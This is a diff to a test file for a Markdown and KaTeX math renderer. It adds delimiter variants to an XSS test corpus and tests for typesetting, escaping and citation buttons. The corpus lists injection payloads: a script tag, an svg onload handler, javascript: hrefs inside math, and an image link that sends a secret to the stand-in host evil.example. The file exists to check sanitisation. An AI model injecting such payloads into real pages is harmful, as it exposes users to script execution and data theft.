@@ -16,10 +16,12 @@ describe("Markdown XSS corpus", () => {
     "![](https://evil.example/?q=secret)",
     "<script>alert(1)</script>",
     "$$\\href{javascript:alert(1)}{x}$$",
-    "$\\href{javascript:alert(1)}{x}$",
-    "$\\htmlClass{x}{y}$",
+    "$$\\htmlClass{x}{y}$$",
     "<svg onload=window.__pwned=1></svg>",
-    "$\\includegraphics{http://x/y.png}$",
+    "$$\\includegraphics{http://x/y.png}$$",
+    "\\(\\href{javascript:alert(1)}{x}\\)",
+    "\\(\\htmlClass{x}{y}\\)",
+    "\\[\\includegraphics{http://x/y.png}\\]",
   ];
   test.each(corpus)("no active content from %s", (input) => {
     const out = html(input);
@@ -28,8 +30,25 @@ describe("Markdown XSS corpus", () => {
 });
 
 describe("Markdown rendering", () => {
-  test("renders inline and display math", () => {
-    expect(html("$x^2$")).toContain('class="katex"');
+  test("typesets the inline and block delimiters real answers use", () => {
+    const out = html("It is\n\\[\ny\n=\n\\frac{a}{b}\\\\[2pt]\n\\]\nwith \\(d_{\\text{model}}\\) and \\(\\cos\\!\\left(x\\right)\\).");
+    expect(out.match(/class="katex"/g)).toHaveLength(3);
+    expect(out.match(/class="katex-display"/g)).toHaveLength(1);
+    expect(out).not.toMatch(/katex-error|<h1/);
+  });
+  test("leaves code, escaped delimiters and dollar amounts as text", () => {
+    const out = html("`\\(a\\)`\n\n```\n\\[\nb\n\\]\n```\n\n\\\\(c\\\\) costs $5 or $10");
+    expect(out).not.toContain('class="katex');
+    expect(out).toContain("<code>\\(a\\)</code>");
+    expect(out).toContain("\\[\nb\n\\]");
+    expect(out).toContain("\\(c\\) costs $5 or $10");
+  });
+  test("a citation beside a formula stays a button", () => {
+    const out = html("\\(x\\)[S1] and\n\\[\ny\n\\]\n[S1]");
+    expect(out.match(/<button/g)).toHaveLength(2);
+    expect(out.match(/class="katex"/g)).toHaveLength(2);
+  });
+  test("renders $$ math", () => {
     expect(html("$$\\frac{a}{b}$$")).toContain('class="katex"');
   });
   test("renders a GFM table", () => {
